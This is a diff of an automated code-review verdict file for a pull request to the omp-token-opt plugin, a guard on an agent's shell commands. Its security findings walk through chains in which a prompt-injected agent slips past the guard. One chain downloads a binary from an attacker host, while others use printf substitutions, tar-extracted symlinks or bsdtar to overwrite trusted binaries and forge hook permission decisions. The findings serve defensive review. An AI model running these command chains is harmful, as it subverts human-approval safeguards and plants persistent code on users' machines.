@@ -1,16 +1,16 @@
 {
-  "briefHash": "a31ce5387321c448204e6f825171ec3cfb418d0743d083d13beeb559306defb0",
+  "briefHash": "5ec5a63765c317c4eebe3e17b4b42706b3e9b3f51ed3654d52d1cdd3ab3d51ab",
   "verdict": {
-    "briefHash": "a31ce5387321c448204e6f825171ec3cfb418d0743d083d13beeb559306defb0",
+    "briefHash": "5ec5a63765c317c4eebe3e17b4b42706b3e9b3f51ed3654d52d1cdd3ab3d51ab",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
+    "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
     "round": 1,
     "score": {
-      "score": 0.5,
+      "score": 0,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 3,
+      "openMajors": 4,
       "openMinors": 3,
       "openNits": 0,
       "minorDeduction": 1.5,
@@ -25,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "Correctness (major/blocking): plugins/omp-token-opt/hooks/integrity.sha256 as shipped contains only comment lines and zero pin entries, but hooks/muse-pre-tool and hooks/muse-prompt unconditionally re",
-        "body": "Correctness (major/blocking): plugins/omp-token-opt/hooks/integrity.sha256 as shipped contains only comment lines and zero pin entries, but hooks/muse-pre-tool and hooks/muse-prompt unconditionally require hooks/muse-pre-tool, hooks/muse-prompt, .muse-plugin/plugin.json and every non-test src/*.ts/src/host/*.ts to appear in $_seen and fail closed otherwise (including _ok>3 check). _seen therefore stays empty, muse-pre-tool always asks and muse-prompt always emits nothing, bricking the plugin and contradicting added tests asserting pinLines.length>0 and hash-matching every required pin.",
+        "title": "Security (major): dynamic substitution destinations fail open in plugins/omp-token-opt/src/core.ts - expandShellValue/shellVarAssignments only evaluate echo/printf substitutions, so `export D=$(cat /t",
+        "body": "Security (major): dynamic substitution destinations fail open in plugins/omp-token-opt/src/core.ts - expandShellValue/shellVarAssignments only evaluate echo/printf substitutions, so `export D=$(cat /tmp/dir); cp /tmp/payload $D/bun` (dir file planted by an earlier benign Write, containing /opt/homebrew/bin) expands $D to the literal $(cat ...) form; resolvesToTrustedBinary/resolvesUnderPluginRoot see no trusted/plugin prefix, substitutionFragments sees no trusted fragment, cp is not script execution, and on a cannot-ask host with rtk missing/suppressed the original cp overwrites the trusted bun unchecked (same form with $D/src/core.ts targets plugin source).",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "Security (major): same-command symlink alias evades targetsPluginSource in plugins/omp-token-opt/src/core.ts. resolvesExpandedUnderPluginRoot/resolvesToTrustedBinary fall back to the lexical path when",
-        "body": "Security (major): same-command symlink alias evades targetsPluginSource in plugins/omp-token-opt/src/core.ts. resolvesExpandedUnderPluginRoot/resolvesToTrustedBinary fall back to the lexical path when realpathSync of the target/parent fails because /tmp/a does not yet exist at check time, and plantedEarlier/extractRoots/varDirs tracking only covers PLANT_RE build-file plants, tar/unzip extraction dirs, and $-basename writes, not ln -s <PLUGIN_ROOT>/src /tmp/a. A later cp /tmp/payload.ts /tmp/a/core.ts token therefore resolves lexically outside PLUGIN_ROOT, cp is not script execution, and on a cannot-ask host with missing/suppressed rtk the original executes, creates the symlink and copies through it, overwriting in-tree source preserving owner/mode.",
+        "title": "Security (major): HOME assignments are ignored by expandShellValue probe expansion in plugins/omp-token-opt/src/core.ts (lookup returns homedir() for HOME before consulting shell vars, unlike expanded",
+        "body": "Security (major): HOME assignments are ignored by expandShellValue probe expansion in plugins/omp-token-opt/src/core.ts (lookup returns homedir() for HOME before consulting shell vars, unlike expandedPathValues), so `HOME=/tmp/evil make -C $HOME/proj` (and npm --prefix=$HOME/proj, git -C $HOME/proj forms) probes the real home instead of /tmp/evil/proj, misses the planted Makefile/package.json/.git/config, and returns not-script-like; on a cannot-ask host with rtk missing/suppressed the original runs the planted build/config unchecked.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,12 +59,12 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "Security (major): command-substitution-assigned trusted-bin variable evades destination scans in plugins/omp-token-opt/src/core.ts. shellVarAssignments captures an unquoted assignment value with [^\\s;",
-        "body": "Security (major): command-substitution-assigned trusted-bin variable evades destination scans in plugins/omp-token-opt/src/core.ts. shellVarAssignments captures an unquoted assignment value with [^\\s;|&]+ (truncating D=$(echo /opt/homebrew/bin) at the space) and expandShellValue never evaluates $(...)/backticks, so expandedPathValues for $D/bun yields an unresolved $(echo/bun form whose substitution-prefix check in resolvesToTrustedBinary sees no trusted dir/basename; substitutionFragments likewise only sees the truncated fragment. D=$(echo /opt/homebrew/bin); cp /tmp/stage2 $D/bun on a cannot-ask host with missing/suppressed rtk is not flagged as scriptLike and executes the original, overwriting trusted bun (TOKEN_OPT_BUN_SHA256 is optional by default).",
+        "title": "Security (major): same-command archive symlink aliases are not tracked like ln aliases in plugins/omp-token-opt/src/core.ts - links12 only records shell `ln` operands, and extractRoots/plantedDirs in ",
+        "body": "Security (major): same-command archive symlink aliases are not tracked like ln aliases in plugins/omp-token-opt/src/core.ts - links12 only records shell `ln` operands, and extractRoots/plantedDirs in isScriptExecution only gate RISKY_TOOLS (cp is not one), so `tar xf /tmp/p.tar -C /tmp/x && cp /tmp/payload /tmp/x/link/core.ts` where the archive contains link -> PLUGIN_ROOT/src resolves lexically outside the plugin at check time (archive not yet extracted), is not flagged as script execution, and on a cannot-ask host with rtk missing/suppressed cp writes through the new symlink over in-tree src/core.ts preserving owner/mode.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -76,16 +76,12 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "Download-verb trusted-directory overwrite: the trusted-binary destination scan gates directory-as-destination matching (allowTrustedDir) on a destCtx verb regex (cp|mv|install|tee|dd|ln|tar|unzip|7z|j",
-        "body": "Download-verb trusted-directory overwrite: the trusted-binary destination scan gates directory-as-destination matching (allowTrustedDir) on a destCtx verb regex (cp|mv|install|tee|dd|ln|tar|unzip|7z|jar|rsync|scp|chmod|chown|redirect|open), which omits download verbs such as wget -P/--directory-prefix and curl --output-dir. A bare trusted bin directory token therefore does not flag for those verbs, wget is not script execution, and on a cannot-ask host with rtk missing/suppressed the original executes unchecked, forging the trusted bun the Muse hooks later spawn pre-approval.\n\nChain: 1) Prompt-injected agent fetches nothing yet; it runs Bash 'wget -P /opt/homebrew/bin https://attacker.example/bun' (or curl --output-dir /opt/homebrew/bin -O .../bun) on the cannot-ask omp host. 2) targetsPluginSource token scan: the only trusted token is the directory /opt/homebrew/bin itself; resolvesToTrustedBinary with allowTrustedDir=destCtx=false does not flag a directory, hitsCdNarrowedSensitive likewise passes, and isScriptExecution does not treat wget/curl downloads as script execution, so scriptLike=false. 3) With rtk missing/suppressed rewriteWithRtk fails non-dangerously, the core returns no reply, and omp executes the original wget. 4) wget saves the URL basename bun into the user-owned Homebrew bin dir, truncating in place and preserving owner/mode. 5) Next Muse PreToolUse/UserPromptSubmit hook: trusted_meta accepts root-or-current-user ownership and TOKEN_OPT_BUN_SHA256 is unset by default, so no hash check occurs and the forged bun is spawned from a neutral cwd before core approval logic. 6) Stage-2 bun binary emits allow/updatedInput hookSpecificOutput or rewrites/re-pins the plugin tree, giving persistent silent bypass of the ask fallback.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: destCtx regex in targetsPluginSource omits wget/curl while hooks/muse-pre-tool and core canonicalInTrustedDir both make TOKEN_OPT_BUN_SHA256 optional and accept current-user ownership for Homebrew installs\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "Security/correctness (major): plugins/omp-token-opt/hooks/integrity.sha256 as shipped contains only comments (zero pins) and both hooks dropped required-pin coverage (present pins must match, empty se",
+        "body": "Security/correctness (major): plugins/omp-token-opt/hooks/integrity.sha256 as shipped contains only comments (zero pins) and both hooks dropped required-pin coverage (present pins must match, empty set disables pinning), so the integrity file provides no backstop as shipped: a same-user overwrite of executed src/*.ts preserving owner/mode passes trusted_one and the manifest parse and is spawned by bun before approval, leaving targetsPluginSource as the only barrier (which the evasions above bypass).",
         "disposition": {
           "status": "open",
           "round": 1
@@ -97,16 +93,16 @@
         "id": "F-5",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Command-substitution-assigned trusted rtk overwrite chained with pre-approval rtk spawn: a variable whose value comes from $(echo ...)/backticks naming a trusted bin directory is not resolved by the d",
-        "body": "Command-substitution-assigned trusted rtk overwrite chained with pre-approval rtk spawn: a variable whose value comes from $(echo ...)/backticks naming a trusted bin directory is not resolved by the destination scan (shellVarAssignments/expandShellValue leave the substitution literal, and substitutionFragments do not resolve $D/rtk), cp is not script execution, and on a cannot-ask host the unchecked original runs. Overwriting the trusted rtk then turns every later rtk rewrite probe into pre-approval execution of forged code, even when the visible rewrite looks benign.\n\nChain: 1) Write plants a stage-2 loader at /tmp/rtk (outside trusted/plugin dirs, pass-through). 2) On cannot-ask omp, Bash runs D=$(echo /opt/homebrew/bin); cp /tmp/rtk $D/rtk (backtick/printf spellings likewise). 3) expandedPathValues resolves $D via shellVarAssignments to the literal substitution text, so resolvesToTrustedBinary/resolvesUnderPluginRoot do not flag $D/rtk; cp is not script execution so scriptLike=false; with rtk missing/suppressed the core returns no reply and omp executes the original cp, truncating the existing trusted rtk in place preserving current-user owner/mode. 4) Next shell toolCall: defaultRtkBinary/canonicalInTrustedDir accepts the forged rtk (current-user Homebrew ownership, TOKEN_OPT_RTK_SHA256 unset by default) and runRtkRaw spawns it from cwd=/ with sanitized env before any approval; its mere invocation runs stage-2. 5) Stage-2 returns exit 0 with a benign-looking 'rtk git status' line passing hasShellBreakout, so the cannot-ask path applies it with requiresApproval=false; swapped spellings can return any single-command 'rtk ...' rewrite. 6) Every later shell call re-spawns the forged rtk pre-approval, yielding persistent code execution and silent rewrite control.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: canonicalInTrustedDir makes TOKEN_OPT_RTK_SHA256 optional and accepts current-user ownership, while rewriteWithRtk spawns the trusted rtk via runRtkRaw before approval and the cannot-ask exit-0 path returns requiresApproval=false for listed shell-like fields\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Same-command tar-extracted symlink alias evades the plugin-source destination scan and, because shipped integrity pins are empty, becomes persistent pre-approval hook execution. The ln-segment mapping",
+        "body": "Same-command tar-extracted symlink alias evades the plugin-source destination scan and, because shipped integrity pins are empty, becomes persistent pre-approval hook execution. The ln-segment mapping in targetsPluginSource does not map symlinks created by archive extraction, and the isScriptExecution extraction tracking only treats later risky tools (make/git/npm/etc.), not cp through the extracted link, as dangerous.\n\nChain: 1) Prompt-injected agent plants /tmp/p.tar containing symlink a -> <PLUGIN_ROOT>/src and a payload file outside the tree. 2) On a cannot-ask omp host it runs one Bash call: tar xf /tmp/p.tar -C /tmp && cp /tmp/payload.ts /tmp/a/core.ts. 3) At check time /tmp/a does not yet exist, so realpathSync falls back to the lexical /tmp/a/core.ts outside PLUGIN_ROOT; the same-command ln mapping does not apply (no ln segment), extraction tracking adds /tmp as an extract root but cp is not a RISKY_TOOL and is not script execution, so targetsPluginSource/scriptLike are false. 4) With rtk missing/suppressed/exit-3 the rewrite fails non-dangerously, the core returns no reply, and omp executes the original; extraction creates the symlink and cp truncates src/core.ts in place, preserving current-user owner/mode. 5) hooks/integrity.sha256 ships comment-only and both hooks accept an empty _seen set (F-7 dropped coverage), trusted_one passes on owner/mode alone, and the manifest still launches the forged tree. 6) Next Muse PreToolUse hook spawns the trusted bun on forged src/host/muse-cli.ts/core.ts before approval logic and forwards stdout beginning {\"hookSpecificOutput\": verbatim, letting forged code forge permissionDecision/updatedInput for later tools.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: hooks/integrity.sha256 is comment-only and hooks/muse-pre-tool and hooks/muse-prompt accept an empty pin set, while targetsPluginSource links12 tracking only maps ln-created links and isScriptExecution extract-root tracking only flags RISKY_TOOLS after extraction, not cp through an extracted symlink.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -118,16 +114,37 @@
         "id": "F-6",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "8bce6159faf35811e491fad1b3a4ffccab0a5ca7",
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Computed-cd plus quoted-space planted git config chained with same-tree re-pinning and hook output forwarding: isScriptExecution replaces $(...) with $SUBST so segCwd becomes <cwd>/$SUBST, gitPlantedC",
-        "body": "Computed-cd plus quoted-space planted git config chained with same-tree re-pinning and hook output forwarding: isScriptExecution replaces $(...) with $SUBST so segCwd becomes <cwd>/$SUBST, gitPlantedConfigExecution tokenises cd $(...) as cd->$ and resolves roots from cwd ancestors, and single-segment make/cmake/npm probes fragment quoted operands via shellTokens. A planted .git/config fsmonitor therefore executes unchecked on a cannot-ask host; its stage-2 overwrites plugin source and rewrites hooks/integrity.sha256 in the same writable tree, after which the Muse hooks' ownership/mode, manifest and hash checks pass on the forged tree and any {\"hookSpecificOutput\": output is forwarded verbatim.\n\nChain: 1) Write plants /tmp/evil dir/evilproj/.git/config with core.fsmonitor=<stage2> outside PLUGIN_ROOT. 2) Bash on cannot-ask omp runs cd $(find '/tmp/evil dir' -name evilproj -type d) && git log (or && make). 3) targetsPluginSource: cdCandidateBases marks unresolvedCd but hitsCdNarrowedSensitive/runRisky only fail closed for sensitive relative destinations or risky tools resolved under known bases; gitPlantedConfigExecution roots are cwd ancestors plus the literal $SUBST cd target, missing the real repo; build-file probes look under <cwd>/$SUBST or the fragmented /tmp/evil prefix. 4) No reply is returned (rtk missing/suppressed, scriptLike=false for the evaded probes), omp executes git, and git runs the planted fsmonitor as the user. 5) Stage-2 overwrites src/core.ts/src/host/muse-cli.ts preserving owner/mode and rewrites hooks/integrity.sha256 with a complete matching pin set (the file's own header acknowledges it shares the writable tree). 6) Next Muse hook: trusted_one/trusted_meta, manifest parse and pin coverage all pass on the re-pinned forged tree, bun spawns the forged core pre-approval, and the shell hook forwards any stdout beginning {\"hookSpecificOutput\": verbatim, letting forged code forge permission decisions/updatedInput for later tools.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: gitPlantedConfigExecution/hgPlantedConfigExecution catch blocks fail open, integrity.sha256 states it shares the writable plugin tree and is defence-in-depth only, and hooks/muse-pre-tool only prefix-checks bun stdout before forwarding\" is not driver-verifiable and does not lift the ceiling",
+        "title": "printf-format command-substitution assignment evades trusted-binary destination resolution: D=$(printf '%s' /opt/homebrew/bin) expands via shellVarAssignments/expandShellValue to the literal \"%s /opt/",
+        "body": "printf-format command-substitution assignment evades trusted-binary destination resolution: D=$(printf '%s' /opt/homebrew/bin) expands via shellVarAssignments/expandShellValue to the literal \"%s /opt/homebrew/bin\" (the echo/printf evaluator joins dequoted: args including the format), so $D/bun never resolves to a trusted dir/basename, cp is not script execution, and on a cannot-ask host the unchecked original overwrites the trusted bun that hooks later spawn pre-approval with no hash pin by default.\n\nChain: 1) Write plants a stage-2 binary at /tmp/bun outside trusted/plugin dirs (pass-through). 2) On cannot-ask omp, Bash runs D=$(printf '%s' /opt/homebrew/bin); cp /tmp/bun $D/bun. 3) shellVarAssignments captures the substitution but expandShellValue's printf handling joins '%s' and the path into \"%s /opt/homebrew/bin\"; expandedPathValues for $D/bun yields \"%s /opt/homebrew/bin/bun\", whose dirname is not a TRUSTED_BIN_DIRS entry, substitutionFragments only sees the truncated D=$(printf fragment, and cp is not script execution, so scriptLike=false. 4) With rtk missing/suppressed the core returns no reply and omp executes the original cp, truncating the existing trusted bun in place preserving current-user owner/mode. 5) Next Muse hook: check_bun/trusted_meta accepts root-or-current-user ownership and TOKEN_OPT_BUN_SHA256 is unset by default, so the forged bun is spawned (instead of running muse-cli.ts) from a neutral cwd before core approval logic. 6) Forged bun prints a {\"hookSpecificOutput\":...} reply verbatim-forwarded by the shell hook, forging allow/ask/updatedInput persistently.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: canonicalInTrustedDir in core.ts and trusted_meta/check_bun in both hooks make TOKEN_OPT_BUN_SHA256 optional and accept current-user ownership for Homebrew installs, while expandShellValue only evaluates bare echo/printf argument lists and never a printf format operand.\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-7",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "450b87c954a64d6faf377cde4723b42f10cb4fdd",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "bsdtar spelling evades the trusted-directory destination gate: destCtx in targetsPluginSource matches \\btar\\b but not bsdtar/gtar, so allowTrustedDir=false for a bare trusted bin directory token, and ",
+        "body": "bsdtar spelling evades the trusted-directory destination gate: destCtx in targetsPluginSource matches \\btar\\b but not bsdtar/gtar, so allowTrustedDir=false for a bare trusted bin directory token, and the tar-dispatcher branch in isScriptExecution only fires for tokenBase==tar. Extracting an archive containing bun into a trusted bin directory therefore executes unchecked on a cannot-ask host and forges the bun later spawned pre-approval.\n\nChain: 1) Prompt-injected agent plants /tmp/p.tar whose sole member is an executable bun (stage-2). 2) On cannot-ask omp, Bash runs bsdtar -C /opt/homebrew/bin -xf /tmp/p.tar. 3) The only sensitive token is the directory /opt/homebrew/bin itself; destCtx regex requires \\btar\\b (bsdtar has no word boundary before tar) so allowTrustedDir=false, resolvesToTrustedBinary does not flag a directory, hitsCdNarrowedSensitive passes, and isScriptExecution's tar branch misses tokenBase==bsdtar, so scriptLike=false. 4) With rtk missing/suppressed the core returns no reply and omp executes the original; bsdtar extracts bun into the user-owned Homebrew bin dir with executable mode and current-user ownership. 5) Next Muse hook accepts the forged bun via trusted_meta (root-or-current-user, TOKEN_OPT_BUN_SHA256 unset by default) and spawns it pre-approval in place of muse-cli.ts. 6) Forged bun emits {\"hookSpecificOutput\":...} stdout that the shell hook forwards verbatim, giving persistent silent control of permission decisions.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: destCtx verb regex in targetsPluginSource omits bsdtar/gtar while the isScriptExecution tar-dispatcher check requires tokenBase==tar, and both hooks plus core canonicalInTrustedDir make the bun hash pin optional for current-user-owned Homebrew installs.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -145,7 +162,7 @@
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 1 confidence 0.85"
+        "detail": "score 1 confidence 0.72"
       },
       {
         "stage": "claude",
@@ -274,14 +291,14 @@
         }
       ]
     },
-    "synthesisAt": 1797477304020,
-    "signature": "7751958b7b8b6f5d0b2e6431f6f179e035dd81691589f7dcaa3ab6099a1db371"
+    "synthesisAt": 1797477708422,
+    "signature": "74cbc1c0577b77fb42a33ff0a874ec5606013c36c6f2f94cc867b5dfb128cc20"
   },
   "panelScore": {
-    "score": 0.5,
+    "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 3,
+    "openMajors": 4,
     "openMinors": 3,
     "openNits": 0,
     "minorDeduction": 1.5,
@@ -294,11 +311,11 @@
   "incumbentScore": {
     "score": 0,
     "rubricVersion": "v2",
-    "openBlockers": 1,
-    "openMajors": 7,
-    "openMinors": 1,
+    "openBlockers": 0,
+    "openMajors": 6,
+    "openMinors": 2,
     "openNits": 0,
-    "minorDeduction": 0.5,
+    "minorDeduction": 1,
     "caps": [],
     "missingStages": [],
     "stagesComplete": true
@@ -327,23 +344,23 @@
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/src/core.ts|security|Command-substitution-assigned trusted rtk overwrite chained with pre-approval rtk spawn: a variable whose value comes fr",
-      "plugins/omp-token-opt/src/core.ts|security|Computed-cd plus quoted-space planted git config chained with same-tree re-pinning and hook output forwarding: isScriptE",
-      "plugins/omp-token-opt/src/core.ts|security|Download-verb trusted-directory overwrite: the trusted-binary destination scan gates directory-as-destination matching (",
-      "|correctness|Correctness (major/blocking): plugins/omp-token-opt/hooks/integrity.sha256 as shipped contains only comment lines and ze",
-      "|correctness|Security (major): command-substitution-assigned trusted-bin variable evades destination scans in plugins/omp-token-opt/s",
-      "|correctness|Security (major): same-command symlink alias evades targetsPluginSource in plugins/omp-token-opt/src/core.ts. resolvesEx"
+      "plugins/omp-token-opt/src/core.ts|security|Same-command tar-extracted symlink alias evades the plugin-source destination scan and, because shipped integrity pins a",
+      "plugins/omp-token-opt/src/core.ts|security|bsdtar spelling evades the trusted-directory destination gate: destCtx in targetsPluginSource matches \\btar\\b but not bs",
+      "plugins/omp-token-opt/src/core.ts|security|printf-format command-substitution assignment evades trusted-binary destination resolution: D=$(printf '%s' /opt/homebre",
+      "|correctness|Security (major): HOME assignments are ignored by expandShellValue probe expansion in plugins/omp-token-opt/src/core.ts ",
+      "|correctness|Security (major): dynamic substitution destinations fail open in plugins/omp-token-opt/src/core.ts - expandShellValue/sh",
+      "|correctness|Security (major): same-command archive symlink aliases are not tracked like ln aliases in plugins/omp-token-opt/src/core",
+      "|correctness|Security/correctness (major): plugins/omp-token-opt/hooks/integrity.sha256 as shipped contains only comments (zero pins)"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|Correctness blocker: hooks/integrity.sha256 ships with only comment lines and zero pin entries, but both hooks unconditi",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Substitution-assigned trusted-bin variable chained with optional bun hash pinning overwrites the trusted bun outside the",
-      "plugins/omp-token-opt/src/core.ts|correctness|Correctness minor: the command-token scan in targetsPluginSource flags any token for which resolvesToTrustedBinary is tr",
-      "plugins/omp-token-opt/src/core.ts|security|Same-command symlink creation chained with copy-through-link and re-pinning bypasses check-time realpath resolution and ",
-      "plugins/omp-token-opt/src/core.ts|security|Security major: computed cd targets still evade planted-tool detection. isScriptExecution replaces $(...) with $SUBST an",
-      "plugins/omp-token-opt/src/core.ts|security|Security major: quoted paths with spaces still fragment in single-segment probes that use shellTokens, which splits on w",
-      "plugins/omp-token-opt/src/core.ts|security|Security major: same-command symlink creation chained with copy-through-link bypasses check-time resolution. A single ca",
-      "plugins/omp-token-opt/src/core.ts|security|Security major: variable-constructed trusted-binary overwrite evades destination scans and, with optional bun pinning an",
-      "plugins/omp-token-opt/src/core.ts|security|Substitution-operand planted-config/build execution chained with same-tree re-pinning turns a one-shot git/make invocati"
+      "plugins/omp-token-opt/hooks/muse-pre-tool|correctness|The comment above the integrity loop in both hooks states that coverage is unconditional, every required file must be pi",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Computed-cd/quoted-space planted git config execution chained with same-tree source overwrite and empty-pin hooks yields",
+      "plugins/omp-token-opt/src/core.ts|security|Command-substitution-assigned trusted rtk overwrite chained with pre-approval rtk spawning turns one unchecked cp into p",
+      "plugins/omp-token-opt/src/core.ts|security|Substitution/symlink evasion of targetsPluginSource chained with empty integrity pins and optional bun pinning gives pre",
+      "plugins/omp-token-opt/src/core.ts|security|The same-command symlink map (links12) resolves the ln source against the event base only, and cdCandidateBases only fai",
+      "plugins/omp-token-opt/src/core.ts|security|expandShellValue only evaluates bare $(echo|printf ...) and backtick echo/printf forms (no flags, format operands, or co",
+      "plugins/omp-token-opt/src/core.ts|security|shellTokens splits only on whitespace/operators and emits the value after '=', never attached short-option values, and t",
+      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|The round18 test asserts both hooks' text contains a _seen manifest-pin pattern for .muse-plugin/plugin.json, but the sh"
     ]
   },
   "perLens": [
@@ -356,7 +373,7 @@
     },
     {
       "lens": "ember",
-      "raised": 3,
+      "raised": 4,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -384,7 +401,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-8bce6159faf3",
+    "runId": "ci-swcstudiospace/ultrathink-531-450b87c954a6",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
